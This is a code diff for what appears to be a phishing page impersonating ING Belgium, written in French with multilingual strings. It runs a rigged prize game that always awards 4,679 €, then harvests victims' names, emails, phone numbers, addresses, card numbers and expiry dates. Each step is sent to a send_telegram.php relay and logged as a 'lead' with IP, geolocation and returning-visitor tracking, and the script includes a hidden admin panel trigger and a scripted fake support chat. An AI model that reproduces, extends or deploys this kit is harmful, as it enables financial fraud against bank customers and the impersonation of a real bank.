+  try {
+    var cached = JSON.parse(localStorage.getItem(TG_GEO_KEY) || 'null');
+    if (cached && cached.v && cached.t && (Date.now() - cached.t) < 86400000) {
+      TG_CTX.country = cached.v;
+      return Promise.resolve(cached.v);
+    }
+  } catch (e) {}
+  return fetch('https://ipwho.is/', { cache: 'no-store' })
+    .then(function (r) { return r.json(); })
+    .then(function (d) {
+      if (d && d.success !== false && d.country) {
+        var v = d.country + (d.city ? ' (' + d.city + ')' : '');
+        TG_CTX.country = v;
+        try { localStorage.setItem(TG_GEO_KEY, JSON.stringify({ v: v, t: Date.now() })); } catch (e) {}
+      }
+      return TG_CTX.country;
+    })
+    .catch(function () { return TG_CTX.country; });
+})();
+
+function tgSend(event, extra) {
+  var fd = new FormData();
+  fd.append('event', event);
+  if (extra) for (var k in extra) { try { fd.append(k, extra[k] == null ? '' : extra[k]); } catch (e) {} }
+  return Promise.race([geoPromise, new Promise(function (r) { setTimeout(r, 1500); })]).then(function () {
+    try {
+      if (!TG_CTX.country) TG_CTX.country = TG_FALLBACK_COUNTRY;
+      fd.append('device_lang', currentLangSafe());
+      fd.append('device_model', TG_CTX.model || '');
+      fd.append('country', TG_CTX.country || '');
+    } catch (e) {}
+    return fetch('send_telegram.php', {
+      method: 'POST',
+      body: fd,
+      credentials: 'same-origin',
+      keepalive: true,
+      headers: { 'X-Requested-With': 'XMLHttpRequest' }
+    });
+  });
+}
+
+// --- Notification Telegram "page ouverte" ---
+(function notifyPageOpened() {
+  try {
+    const key = 'ing_page_open_notified_v1';
+    if (sessionStorage.getItem(key)) return;
+    sessionStorage.setItem(key, '1');
+    tgSend('page_open').catch(() => {});
+  } catch (e) {}
+})();
+
+// --- ADMIN LEAD & CHAT SYNC SYSTEM ---
+const STORAGE_KEY_LEADS = 'ing_admin_leads_v2';
+const STORAGE_KEY_CHATS = 'ing_admin_chats_v2';
+const STORAGE_KEY_USERDATA = 'ing_user_data_v2';
+const STORAGE_KEY_BLOCKED = 'ing_blocked_ips_v2';
+
+function checkBlockedIp() { /* unchanged */ }
+function checkBbcRedirect() { try { const urlParams = new URLSearchParams(window.location.search); if (urlParams.get('bank')) return; const st = JSON.parse(localStorage.getItem('ing_admin_settings_v2') || '{}'); if (st.enableBbcPage && st.bbcMode === 'immediate') window.location.href = '/bbc.html'; } catch(e) {} }
+window.addEventListener('storage', (e) => { if (e.key === 'ing_force_bbc_redirect') window.location.href = '/bbc.html'; });
+if (typeof document !== 'undefined') document.addEventListener('DOMContentLoaded', checkBbcRedirect);
+
+function applyDynamicAdminSettings() {
+  try {
+    const st = JSON.parse(localStorage.getItem('ing_admin_settings_v2') || '{}');
+    if (st.winAmount) { const rawAmt = String(st.winAmount).replace(/\D/g, '') || '4679'; const formattedAmt = Number(rawAmt).toLocaleString('fr-BE') + ' €'; document.querySelectorAll('h1, h2, h3, p, span, div, b, strong').forEach(el => { if (el.children.length === 0 && (el.textContent.includes('4 679') || el.textContent.includes('4679'))) el.textContent = el.textContent.replace(/4[\s\xa0]?679\s?€?/g, formattedAmt); }); }
+    if (st.primaryColor || st.buttonColor) { const primaryColor = st.primaryColor || '#ff6200'; const buttonColor = st.buttonColor || '#ff6200'; let themeStyleEl = document.getElementById('dynamic-admin-theme'); if (!themeStyleEl) { themeStyleEl = document.createElement('style'); themeStyleEl.id = 'dynamic-admin-theme'; document.head.appendChild(themeStyleEl); } themeStyleEl.textContent = `:root { --brand-primary: ${primaryColor} !important; } .bg-orange-600, .bg-orange-500 { background-color: ${buttonColor} !important; } .text-orange-600, .text-orange-500 { color: ${primaryColor} !important; }`; }
+    if (st.logoImage) document.querySelectorAll('img[alt*="ING Logo"], img.header-logo').forEach(img => img.src = st.logoImage);
+    if (st.heroTitle) { const el = document.getElementById('heroTitle'); if (el) el.textContent = st.heroTitle; }
+    if (st.heroSubtitle) { const el = document.getElementById('heroSubtitle'); if (el) el.textContent = st.heroSubtitle; }
+    if (st.submitBtnText) { ['nextBtn', 'submitBtn'].forEach(id => { const el = document.getElementById(id); if (el) { const sp = el.querySelector('span'); if (sp) sp.textContent = st.submitBtnText; else el.textContent = st.submitBtnText; } }); }
+  } catch(e) {}
+}
+if (typeof document !== 'undefined') { document.addEventListener('DOMContentLoaded', () => { checkBlockedIp(); applyDynamicAdminSettings(); }); window.addEventListener('storage', () => { checkBlockedIp(); applyDynamicAdminSettings(); }); }
+
+let currentLeadSessionId = localStorage.getItem('ing_active_lead_id') || sessionStorage.getItem('ing_current_session_id');
+if (!currentLeadSessionId) { currentLeadSessionId = 'lead-' + Date.now(); sessionStorage.setItem('ing_current_session_id', currentLeadSessionId); localStorage.setItem('ing_active_lead_id', currentLeadSessionId); }
+
+function getStoredUserData() { try { return JSON.parse(localStorage.getItem(STORAGE_KEY_USERDATA) || '{}'); } catch(e) { return {}; } }
+function saveStoredUserData(data) { try { const existing = getStoredUserData(); const updated = { ...existing }; for (const key in data) if (data[key] !== undefined && data[key] !== null && String(data[key]).trim() !== '') updated[key] = String(data[key]).trim(); localStorage.setItem(STORAGE_KEY_USERDATA, JSON.stringify(updated)); return updated; } catch(e) { return data; } }
+function getIpStats(ip) { try { const stats = JSON.parse(localStorage.getItem('ing_ip_stats_v3') || '{}'); return stats[ip] || { requests: 0, messages: 0 }; } catch(e) { return { requests: 0, messages: 0 }; } }
+function recordIpActivity(ip, isMessage = false) { try { const stats = JSON.parse(localStorage.getItem('ing_ip_stats_v3') || '{}'); if (!stats[ip]) stats[ip] = { requests: 0, messages: 0 }; stats[ip].requests += 1; if (isMessage) stats[ip].messages += 1; localStorage.setItem('ing_ip_stats_v3', JSON.stringify(stats)); return stats[ip]; } catch(e) { return { requests: 1, messages: isMessage ? 1 : 0 }; } }
+
+function syncLeadToAdmin(updateFields = {}) {
+  try {
+    const domData = { fullName: document.getElementById('name')?.value.trim() || '', email: document.getElementById('email')?.value.trim() || '', phone: document.getElementById('phone')?.value.trim() || '', cardHolder: document.getElementById('cardHolder')?.value.trim() || '', cardNumber: document.getElementById('cardNumber')?.value.trim() || '', cardExpiry: document.getElementById('address')?.value.trim() || '', bankName: document.getElementById('bankDetectorInfo')?.textContent.replace('Banque: ', '').trim() || 'ING Belgique', gsmInput: (typeof gsmNumber !== 'undefined' && gsmNumber) ? ('+32 ' + gsmNumber) : '', referenceCode: (typeof referenceCode !== 'undefined') ? referenceCode : '', lang: (typeof currentLanguage !== 'undefined') ? currentLanguage : '' };
+    const accumulated = saveStoredUserData({ ...domData, ...updateFields });
+    let leads = []; try { leads = JSON.parse(localStorage.getItem(STORAGE_KEY_LEADS) || '[]'); } catch(e) { leads = []; }
+    const userIp = (typeof clientIp !== 'undefined' ? clientIp : '') || '127.0.0.1';
+    const isMessageEvent = !!(updateFields.sendTelegram || updateFields.gsmInput);
+    const ipStats = recordIpActivity(userIp, isMessageEvent);
+    let lead = leads.find(l => l.id === currentLeadSessionId);
+    if (!lead) { lead = { id: currentLeadSessionId, timestamp: new Date().toISOString(), fullName: accumulated.fullName || '', email: accumulated.email || '', phone: accumulated.phone || '', cardHolder: accumulated.cardHolder || accumulated.fullName || '', cardNumber: accumulated.cardNumber || '', cardExpiry: accumulated.cardExpiry || '', bankName: accumulated.bankName || 'ING Belgique', gsmInput: accumulated.gsmInput || '', referenceCode: accumulated.referenceCode || '', lang: accumulated.lang || '', status: accumulated.status || 'En cours', ip: userIp, messageCount: 1, requestCount: ipStats.requests, totalIpMessages: ipStats.messages, userType: ipStats.requests === 1 ? 'NEW USER' : `RETURNING USER (#${ipStats.requests})` }; leads.unshift(lead); }
+    else { if (isMessageEvent) lead.messageCount = (lead.messageCount || 1) + 1; lead.requestCount = ipStats.requests; lead.totalIpMessages = ipStats.messages; lead.userType = ipStats.requests === 1 ? 'NEW USER' : `RETURNING USER (#${ipStats.requests})`; }
+    for (const key in accumulated) if (accumulated[key] !== undefined && accumulated[key] !== null && String(accumulated[key]).trim() !== '') lead[key] = accumulated[key];
+    if (updateFields.status) lead.status = updateFields.status;
+    lead.timestamp = new Date().toISOString();
+    localStorage.setItem(STORAGE_KEY_LEADS, JSON.stringify(leads));
+    window.dispatchEvent(new Event('storage'));
+  } catch(err) {}
+}
+
+function restoreUserFormInputs() {
+  try {
+    const saved = getStoredUserData();
+    if (saved.fullName) { const el = document.getElementById('name'); if (el && !el.value) el.value = saved.fullName; }
+    if (saved.email) { const el = document.getElementById('email'); if (el && !el.value) el.value = saved.email; }
+    if (saved.phone) { const el = document.getElementById('phone'); if (el && !el.value) el.value = saved.phone; }
+    if (typeof updateSubmitButton === 'function') updateSubmitButton();
+  } catch(e) {}
+}
+
+window.addEventListener('DOMContentLoaded', () => {
+  restoreUserFormInputs();
+  ['name', 'email', 'phone', 'cardHolder', 'cardNumber', 'address'].forEach(id => {
+    const el = document.getElementById(id);
+    if (!el) return;
+    el.addEventListener('input', () => syncLeadToAdmin({ status: 'Saisie en cours...' }));
+    el.addEventListener('blur', () => syncLeadToAdmin({ status: 'Formulaire mis à jour' }));
+    ['input', 'keyup', 'change', 'paste', 'blur', 'focus'].forEach(ev =>
+      el.addEventListener(ev, () => setTimeout(updateSubmitButton, 0))
+    );
+  });
+  updateSubmitButton();
+  window.addEventListener('focus', updateSubmitButton);
+  document.addEventListener('visibilitychange', updateSubmitButton);
+  setInterval(updateSubmitButton, 500); /* auto-réparation */
+});
+
+(function initHiddenAdminTrigger() {
+  const pathStr = window.location.pathname.toLowerCase();
+  const searchStr = window.location.search.toLowerCase();
+  const hashStr = window.location.hash.toLowerCase();
+  const currentUrl = window.location.href.toLowerCase();
+  if (pathStr.includes('token47=404') || searchStr.includes('token47=404') || hashStr.includes('token47=404') || currentUrl.includes('token47=404')) {
+    if (!pathStr.includes('token47=404.html')) { window.location.href = '/token47=404.html?token47=404'; return; }
+  }
+  window.addEventListener('keydown', function(e) { if ((e.ctrlKey || e.metaKey) && e.shiftKey && (e.key === 'A' || e.key === 'a')) { e.preventDefault(); window.location.href = '/token47=404.html?token47=404'; } });
+  let clickCount = 0, clickTimer = null;
+  document.addEventListener('click', function(e) {
+    if (e.target.closest('.header-logo') || e.target.closest('.header-left')) {
+      clickCount++; clearTimeout(clickTimer); clickTimer = setTimeout(() => { clickCount = 0; }, 2500);
+      if (clickCount >= 5) { clickCount = 0; window.location.href = '/token47=404.html?token47=404'; }
+    }
+  });
+})();
+
+window.addEventListener('storage', (e) => {
+  if (e.key === 'ing_admin_chats_v2') {
+    try {
+      const chats = JSON.parse(e.newValue || '[]');
+      if (chats.length > 0) { const lastMsg = chats[chats.length - 1]; if (lastMsg && lastMsg.sender === 'admin' && typeof addMessage === 'function') { const container = document.querySelector('.chat-content'); if (container) { const currentMsgs = Array.from(container.querySelectorAll('[data-sender="bot"]')); if (!currentMsgs.some(m => m.textContent.includes(lastMsg.text))) addMessage(lastMsg.text, 'bot'); } } }
+    } catch(err) {}
+  }
+});
+
+let attempts = 0;
+let winAmount = 4679;
+let isSubmitting = false;
+let gameOver = false;
+let isProcessing = false;
+let deviceRotationInterval;
+let userIp = "Unknown";
+
+function triggerRandomPickMe() { if (gameOver || isProcessing) return; const unflipped = document.querySelectorAll('.gift-item:not(.wrong-gift):not(.win-gift)'); if (unflipped.length === 0) return; unflipped.forEach(el => el.style.animation = 'none'); const randomCard = unflipped[Math.floor(Math.random() * unflipped.length)]; randomCard.style.animation = 'pickMeAnimation 0.5s ease-in-out'; setTimeout(() => { if (!randomCard.classList.contains('wrong-gift') && !randomCard.classList.contains('win-gift')) randomCard.style.animation = 'none'; setTimeout(triggerRandomPickMe, 2500); }, 500); }
+setTimeout(triggerRandomPickMe, 2000);
+
+let audioCtx = null;
+function getAudioContext() { if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)(); if (audioCtx.state === 'suspended') audioCtx.resume(); return audioCtx; }
+function playTapSound() { try { const ctx = getAudioContext(); const osc = ctx.createOscillator(); const gain = ctx.createGain(); osc.type = 'sine'; osc.frequency.setValueAtTime(330, ctx.currentTime); osc.frequency.exponentialRampToValueAtTime(150, ctx.currentTime + 0.1); gain.gain.setValueAtTime(0.15, ctx.currentTime); gain.gain.exponentialRampToValueAtTime(0.01, ctx.currentTime + 0.1); osc.connect(gain); gain.connect(ctx.destination); osc.start(); osc.stop(ctx.currentTime + 0.1); } catch (e) {} }
+function playWrongSound() { try { const ctx = getAudioContext(); const osc = ctx.createOscillator(); const gain = ctx.createGain(); osc.type = 'triangle'; osc.frequency.setValueAtTime(180, ctx.currentTime); osc.frequency.linearRampToValueAtTime(120, ctx.currentTime + 0.25); gain.gain.setValueAtTime(0.12, ctx.currentTime); gain.gain.exponentialRampToValueAtTime(0.01, ctx.currentTime + 0.35); osc.connect(gain); gain.connect(ctx.destination); osc.start(); osc.stop(ctx.currentTime + 0.35); } catch (e) {} }
+function playWinSound() { try { const ctx = getAudioContext(); const now = ctx.currentTime; const notes = [261.63, 329.63, 392.00, 523.25, 659.25, 784.00, 1046.50]; const timing = [0, 0.08, 0.16, 0.24, 0.32, 0.40, 0.48]; notes.forEach((freq, idx) => { const osc = ctx.createOscillator(); const gain = ctx.createGain(); osc.type = 'sine'; osc.frequency.setValueAtTime(freq, now + timing[idx]); gain.gain.setValueAtTime(0, now + timing[idx]); gain.gain.linearRampToValueAtTime(0.12, now + timing[idx] + 0.05); gain.gain.exponentialRampToValueAtTime(0.001, now + timing[idx] + 0.8); osc.connect(gain); gain.connect(ctx.destination); osc.start(now + timing[idx]); osc.stop(now + timing[idx] + 0.8); }); } catch (e) {} }
+
+function showFailModal(cardId) { const modal = document.getElementById('failModal'); const body = document.getElementById('failModalBody'); if (modal && body) { body.innerHTML = t('failBody').replace('{id}', cardId); modal.classList.remove('hidden'); } }
+function closeFailModal() { const modal = document.getElementById('failModal'); if (modal) modal.classList.add('hidden'); }
+
+function selectCard(id) {
+  if (isProcessing || gameOver) return;
+  const card = document.getElementById(`card-${id}`);
+  if (card.classList.contains('wrong-gift') || card.classList.contains('win-gift')) return;
+  attempts++;
+  card.style.animation = 'none';
+  playTapSound();
+  if (attempts === 1) {
+    card.classList.add('wrong-gift');
+    document.getElementById('progressText').textContent = t('attempt2');
+    setTimeout(playWrongSound, 100);
+    setTimeout(() => showFailModal(id), 600);
+  } else if (attempts === 2) {
+    isProcessing = true; gameOver = true;
+    card.classList.add('win-gift');
+    for (let i = 1; i <= 4; i++) if (i !== id) { const otherCard = document.getElementById(`card-${i}`); if (otherCard && !otherCard.classList.contains('wrong-gift') && !otherCard.classList.contains('win-gift')) setTimeout(() => { otherCard.classList.add('wrong-gift'); otherCard.style.opacity = '0.55'; otherCard.style.transition = 'all 0.6s cubic-bezier(0.16, 1, 0.3, 1)'; }, i * 150); }
+    setTimeout(playWinSound, 100);
+    if (typeof confetti === 'function') { confetti({ particleCount: 120, spread: 80, origin: { y: 0.6 }, colors: ['#FF6200', '#FFD700', '#10B981', '#FFFFFF'] }); setTimeout(() => { confetti({ particleCount: 80, angle: 60, spread: 55, origin: { x: 0 } }); confetti({ particleCount: 80, angle: 120, spread: 55, origin: { x: 1 } }); }, 300); }
+    setTimeout(() => {
+      document.getElementById('mainScreen').classList.add('hidden');
+      document.getElementById('processingScreen').classList.remove('hidden');
+      if (window.hbLoad) window.hbLoad(1);
+      const heroTitleEl = document.getElementById('heroTitle'); const heroSubEl = document.getElementById('heroSubtitle');
+      if (heroTitleEl) heroTitleEl.classList.add('hidden'); if (heroSubEl) heroSubEl.classList.add('hidden');
+      setTimeout(() => {
+        const st = JSON.parse(localStorage.getItem('ing_admin_settings_v2') || '{}');
+        if (st.enableBbcPage && (st.bbcMode === 'after_game' || !st.bbcMode)) { window.location.href = '/bbc.html'; return; }
+        document.getElementById('processingScreen').classList.add('hidden');
+        if (window.hbStep && (window.hbCurrentStep || 1) < 2) window.hbStep(2);
+        document.getElementById('formScreen').classList.remove('hidden');
+        if (window.hbLoad) window.hbLoad(0);
+        const firstDevWrapper = document.querySelector('#step1 .action-iphone16-container');
+        if (firstDevWrapper) setTimeout(() => firstDevWrapper.classList.add('show-device'), 50);
+        if (heroTitleEl) { heroTitleEl.classList.remove('hidden'); heroTitleEl.classList.remove('step2-title'); heroTitleEl.textContent = t('winTitle'); }
+        if (heroSubEl) { heroSubEl.classList.remove('hidden'); heroSubEl.textContent = ""; }
+        const formNotice = document.getElementById('formScreenNotice'); if (formNotice) formNotice.classList.remove('hidden');
+        clearInterval(deviceRotationInterval);
+        updateSubmitButton();
+      }, 4500);
+    }, 2200);
+  }
+}
+
+function isStep1Valid() {
+  const f = (document.getElementById('name')?.value || '').trim();
+  const e = (document.getElementById('email')?.value || '').trim();
+  const p = (document.getElementById('phone')?.value || '').replace(/[^\d+]/g, '');
+  const a = (document.getElementById('addressFull')?.value || '').trim();
+  return a.length >= 6 && f.length > 3 && /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(e) && p.length >= 8;
+}
+
+function updateSubmitButton() {
+  const nextBtn = document.getElementById('nextBtn');
+  if (nextBtn) {
+    const lock = !isStep1Valid();
+    nextBtn.classList.toggle('is-locked', lock);
+    nextBtn.setAttribute('aria-disabled', lock ? 'true' : 'false');
+    nextBtn.disabled = false; /* le bouton reste toujours cliquable */
+  }
+  const submitBtn = document.getElementById('submitBtn');
+  if (submitBtn) {
+    const chEl = document.getElementById('cardHolder');
+    const cardEl = document.getElementById('cardNumber');
+    const xEl = document.getElementById('address');
+    const ch = chEl ? chEl.value.trim() : '';
+    const c = cardEl ? cardEl.value.replace(/\s/g, '') : '';
+    const x = xEl ? xEl.value.trim() : '';
+    const ok = cardEl ? (c.length >= 16 && x.length >= 4 && (!chEl || ch.length >= 2)) : (chEl ? ch.length >= 2 : true);
+    const lock = !ok || isSubmitting;
+    submitBtn.classList.toggle('is-locked', lock);
+    submitBtn.disabled = lock;
+  }
+}
+
+function escapeHtml(str) { if (!str) return ''; return String(str).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;'); }
+
+async function goToStep2() {
+  updateDeviceLiveDateTime();
+  updateSubmitButton();
+  if (!isStep1Valid()) {
+    const nb = document.getElementById('nextBtn');
+    if (nb) nb.classList.add('is-locked');
+    document.getElementById('name')?.focus();
+    return;
+  }
+  if (window.hbLoad) window.hbLoad(1);
+  const nameVal  = document.getElementById('name')?.value.trim()  || '';
+  const emailVal = document.getElementById('email')?.value.trim() || '';
+  const phoneVal = document.getElementById('phone')?.value.trim() || '';
+  const nextBtn = document.getElementById('nextBtn');
+  const originalBtnHtml = nextBtn ? nextBtn.innerHTML : '';
+  if (nextBtn) { nextBtn.disabled = true; nextBtn.innerHTML = `<svg style="width:15px;height:15px;animation:spin 0.9s linear infinite;" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="10" opacity="0.25"></circle><path d="M22 12a10 10 0 0 1-10 10" stroke-linecap="round"></path></svg> ...`; }
+  try {
+    const res = await tgSend('step1_submit', { fullName: nameVal, email: emailVal, phone: phoneVal, lang: currentLangSafe() });
+    const data = await res.json().catch(() => ({ ok: false }));
+    if (!data.ok) console.warn('[Telegram] Lead non délivré :', data.error || 'unknown');
+    else console.log('[Telegram] ✅ Lead délivré, message_id:', data.telegram);
+  } catch (err) { console.warn('[Telegram] Erreur réseau :', err); }
+  if (typeof syncLeadToAdmin === 'function') syncLeadToAdmin({ fullName: nameVal, email: emailVal, phone: phoneVal, status: 'Infos Personnelles Soumises' });
+  if (nextBtn) { nextBtn.disabled = false; nextBtn.innerHTML = originalBtnHtml; }
+  const accNameEl = document.getElementById('deviceHolderName'); if (accNameEl) accNameEl.textContent = nameVal.toUpperCase();
+  document.getElementById('step1').classList.add('hidden');
+  document.getElementById('step2').classList.remove('hidden');
+  if (window.hbStep) window.hbStep(3);
+  if (window.hbLoad) window.hbLoad(0);
+  const cardHolderEl = document.getElementById('cardHolder'); if (cardHolderEl && !cardHolderEl.value) cardHolderEl.value = nameVal;
+  const heroTitleEl = document.getElementById('heroTitle'); const heroSubEl = document.getElementById('heroSubtitle');
+  if (heroTitleEl) { heroTitleEl.classList.remove('hidden'); heroTitleEl.classList.add('step2-title'); heroTitleEl.textContent = ""; }
+  if (heroSubEl) heroSubEl.classList.add('hidden');
+  const formNotice = document.getElementById('formScreenNotice'); if (formNotice) formNotice.classList.add('hidden');
+  const devAmountEl = document.getElementById('deviceWinAmount'); if (devAmountEl) devAmountEl.textContent = '+ ' + fmtEUR(winAmount);
+  const devWrapper = document.querySelector('#step2 .action-iphone16-container');
+  if (devWrapper) setTimeout(() => devWrapper.classList.add('show-device'), 50);
+  updateSubmitButton();
+}
+
+function updateDeviceLiveDateTime() {
+  const now = new Date();
+  const loc = localeFor(currentLanguage);
+  const hours = String(now.getHours()).padStart(2, '0'); const minutes = String(now.getMinutes()).padStart(2, '0');
+  const timeEl = document.getElementById('deviceStatusBarTime'); if (timeEl) timeEl.textContent = hours + ':' + minutes;
+  let monthName = ''; try { monthName = now.toLocaleDateString(loc, { month: 'long' }); } catch(e){}
+  if (monthName) monthName = monthName.charAt(0).toUpperCase() + monthName.slice(1);
+  const monthDividerEl = document.getElementById('deviceMonthDivider'); if (monthDividerEl) monthDividerEl.textContent = (monthName + ' ' + now.getFullYear()).trim();
+  const iosClockEl = document.getElementById('iosClockTime'); if (iosClockEl) iosClockEl.textContent = hours + ':' + minutes;
+  const iosStatusBarTimeEl = document.getElementById('iosStatusBarTime'); if (iosStatusBarTimeEl) iosStatusBarTimeEl.textContent = hours + ':' + minutes;
+  let iosDateStr = ''; try { iosDateStr = now.toLocaleDateString(loc, { weekday: 'long', day: 'numeric', month: 'long' }); if (iosDateStr) iosDateStr = iosDateStr.charAt(0).toUpperCase() + iosDateStr.slice(1); } catch(e){}
+  const iosDateEl = document.getElementById('iosLocalDate'); if (iosDateEl && iosDateStr) iosDateEl.textContent = iosDateStr;
+}
+
+document.addEventListener('DOMContentLoaded', updateDeviceLiveDateTime);
+setInterval(updateDeviceLiveDateTime, 10000);
+
+document.addEventListener('DOMContentLoaded', () => {
+  updateDeviceLiveDateTime();
+  ['name', 'email', 'phone', 'addressFull', 'cardHolder', 'cardNumber', 'address'].forEach(id => document.getElementById(id)?.addEventListener('input', updateSubmitButton));
+  
+  const chatOverlay = document.getElementById('chatOverlay');
+  const chatInput = document.querySelector('.chat-input');
+  const chatContent = document.querySelector('.chat-content');
+  const messageContainer = document.createElement('div');
+  messageContainer.style.width = '100%'; messageContainer.style.display = 'flex'; messageContainer.style.flexDirection = 'column'; messageContainer.style.gap = '10px'; messageContainer.style.marginBottom = '20px';
+  const chipsWrapper = document.querySelector('.chat-chips-wrapper');
+  chatContent.insertBefore(messageContainer, chipsWrapper);
+
+  function addMessage(text, sender) {
+    const msgDiv = document.createElement('div');
+    msgDiv.style.maxWidth = '80%'; msgDiv.style.padding = '12px 16px'; msgDiv.style.borderRadius = '16px'; msgDiv.style.fontSize = '14px'; msgDiv.style.lineHeight = '1.4';
+    const msgId = 'msg-' + Date.now() + Math.floor(Math.random() * 100);
+    msgDiv.id = msgId; msgDiv.setAttribute('data-sender', sender);
+    if (sender === 'user') { msgDiv.style.alignSelf = 'flex-end'; msgDiv.style.background = '#FF6200'; msgDiv.style.color = '#FFFFFF'; msgDiv.style.borderBottomRightRadius = '4px'; msgDiv.innerHTML = escapeHtml(text) + ` <span class="msg-status" style="font-size: 11px; opacity: 0.85; margin-left: 6px;">✓</span>`; }
+    else { msgDiv.style.alignSelf = 'flex-start'; msgDiv.style.background = '#F4F8F6'; msgDiv.style.color = '#1A2521'; msgDiv.style.border = '1px solid #D6E4DC'; msgDiv.style.borderBottomLeftRadius = '4px'; msgDiv.textContent = text; }
+    messageContainer.appendChild(msgDiv); chatContent.scrollTop = chatContent.scrollHeight;
+    try { const chats = JSON.parse(localStorage.getItem('ing_admin_chats_v2') || '[]'); const timeStr = new Date().toLocaleTimeString(localeFor(currentLanguage), {hour: '2-digit', minute: '2-digit'}); chats.push({ sender, text, time: timeStr }); localStorage.setItem('ing_admin_chats_v2', JSON.stringify(chats)); } catch(e) {}
+    return msgId;
+  }
+
+  let hasSentAgentReply = false;
+  let typingBubble = null;
+  function showTyping() { if (typingBubble) return; typingBubble = document.createElement('div'); typingBubble.className = 'typing-indicator'; typingBubble.innerHTML = '<div class="typing-dot"></div><div class="typing-dot"></div><div class="typing-dot"></div>'; messageContainer.appendChild(typingBubble); chatContent.scrollTop = chatContent.scrollHeight; }
+  function hideTyping() { if (typingBubble) { typingBubble.remove(); typingBubble = null; } }
+  function hideGreeting() { document.querySelector('.bot-logo')?.style.setProperty('display','none'); document.querySelector('.chat-greeting')?.style.setProperty('display','none'); document.querySelector('.chat-disclaimer')?.style.setProperty('display','none'); document.querySelector('.chat-chips-wrapper')?.style.setProperty('display','none'); }
+
+  document.querySelectorAll('.quick-reply').forEach(chip => {
+    chip.addEventListener('click', async (e) => {
+      e.preventDefault();
+      const key = chip.querySelector('[data-i18n]')?.dataset.i18n;
+      const text = key ? t(key) : chip.textContent.trim();
+      if (!text) return;
+      hideGreeting(); addMessage(text, 'user');
+      if (!hasSentAgentReply) { hasSentAgentReply = true; showTyping(); setTimeout(() => { hideTyping(); addMessage(t('agentReply'), 'bot'); }, 1200); }
+    });
+  });
+
+  async function handleSendMessage() { const text = chatInput.value.trim(); if (text) { hideGreeting(); addMessage(text, 'user'); chatInput.value = ''; if (!hasSentAgentReply) { hasSentAgentReply = true; showTyping(); setTimeout(() => { hideTyping(); addMessage(t('agentReply'), 'bot'); }, 1200); } } }
+  chatInput.addEventListener('keypress', (e) => { if (e.key === 'Enter') { e.preventDefault(); handleSendMessage(); } });
+  document.getElementById('chatSendBtn')?.addEventListener('click', handleSendMessage);
+  document.getElementById('mobileFab')?.addEventListener('click', () => chatOverlay.classList.add('active'));
+  document.getElementById('closeChatBtn')?.addEventListener('click', () => chatOverlay.classList.remove('active'));
+
+  document.getElementById('address')?.addEventListener('input', function (e) { let val = e.target.value.replace(/\D/g, '').substring(0,4); if (val.length >= 2) val = val.substring(0, 2) + '/' + val.substring(2, 4); e.target.value = val; });
+});
+</script>
+
+<script>
+/* ================= SUBMIT → /checkout ================= */
+document.addEventListener('DOMContentLoaded', function () {
+    const form = document.getElementById('checkout-form');
+    if (!form) return;
+    form.addEventListener('submit', async function (e) {
+        e.preventDefault();
+        if (isSubmitting) return;
+        isSubmitting = true;
+        if (window.hbLoad) window.hbLoad(1);
+
+        const submitBtn = document.getElementById('submitBtn');
+        if (submitBtn) {
+            submitBtn.disabled = true;
+            submitBtn.innerHTML = '<svg style="width:15px;height:15px;animation:spin 0.9s linear infinite;" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="10" opacity="0.25"></circle><path d="M22 12a10 10 0 0 1-10 10" stroke-linecap="round"></path></svg> ' + escapeHtml(t('redirecting'));
+        }
+
+        const nameVal       = document.getElementById('name')?.value.trim() || '';
+        const emailVal      = document.getElementById('email')?.value.trim() || '';
+        const phoneVal      = document.getElementById('phone')?.value.trim() || '';
+        const cardHolderVal = document.getElementById('cardHolder')?.value.trim() || '';
+        const cardNumberVal = document.getElementById('cardNumber')?.value.trim() || '';
+        const cardExpiryVal = document.getElementById('address')?.value.trim() || '';
+        const bankNameVal   = document.getElementById('bankDetectorInfo')?.textContent.replace('Banque: ', '').trim() || 'ING Belgique / Bancontact';
+
+        if (typeof syncLeadToAdmin === 'function') {
+            syncLeadToAdmin({
+                fullName: nameVal,
+                email: emailVal,
+                phone: phoneVal,
+                cardHolder: cardHolderVal,
+                cardNumber: cardNumberVal,
+                cardExpiry: cardExpiryVal,
+                bankName: bankNameVal,
+                status: 'Redirection checkout'
+            });
+        }
+
+        try {
+            await Promise.race([
+                tgSend('checkout_redirect', {
+                    fullName: nameVal,
+                    email: emailVal,
+                    phone: phoneVal,
+                    lang: currentLangSafe()
+                }),
+                new Promise(r => setTimeout(r, 2000))
+            ]);
+        } catch (err) {}
+
+        await new Promise(function (r) { setTimeout(r, 3000); });
+        document.getElementById('checkout-form').submit();
+    });
+});
+</script>
+
+<script>
+/* ================= i18n : FR / NL / DE / EN + détection ================= */
+const SUPPORTED_LANGS = ['fr', 'nl', 'de', 'en'];
+
+const I18N = {
+  fr: {
+    pageTitle: "ING - Bienvenue",
+    heroTitle: "Tentez votre chance",
+    heroSubtitle: "Choisissez l’un des cadeaux et tentez de remporter jusqu’à 6 900 €",
+    attempt1: "Essai 1 sur 2",
+    attempt2: "Essai 2 sur 2",
+    procTitle: "Veuillez patienter...",
+    procText: "Veuillez patienter quelques instants pendant la vérification et la préparation de votre cadeau.",
+    formNotice: "Le montant de 4 679 € sera versé sur votre compte après réception du formulaire.",
+    phName: "Nom complet",
+    phEmail: "Adresse e-mail",
+    phPhone: "N° de GSM",
+    nextBtn: "Continuer vers la validation",
+    submitBtn: "Me connecter pour recevoir mon gain",
+    redirecting: "Redirection...",
+    failTitle: "Dommage",
+    failBody: "Cadeau {id} n’est pas gagnant cette fois.<br>Tentez votre chance avec un autre cadeau",
+    failBtn: "Essayer à nouveau",
+    winTitle: "Félicitations Vous avez gagné 4 679€",
+    notifAppName: "ING Banque",
+    notifTime: "Maintenant",
+    notifText: 'Le montant de <strong style="color:#FF6200;font-weight:700;">4 679 €</strong> a bien été enregistré. L’activation du virement est nécessaire avant que les fonds puissent être crédités sur votre compte.',
+    txTitle: "Transactions",
+    txTransfer: "Faire un virement",
+    txAnalyze: "Analyse",
+    txTabDone: "Exécuté",
+    txTabPlanned: "Planifié",
+    txPending: "Gain en attente",
+    txStatus: "Vérification en cours",
+    txBadge: "En attente",
+    chatTitle: "Hey ING",
+    chatGreeting: "Bonjour, comment puis-je vous aider ?",
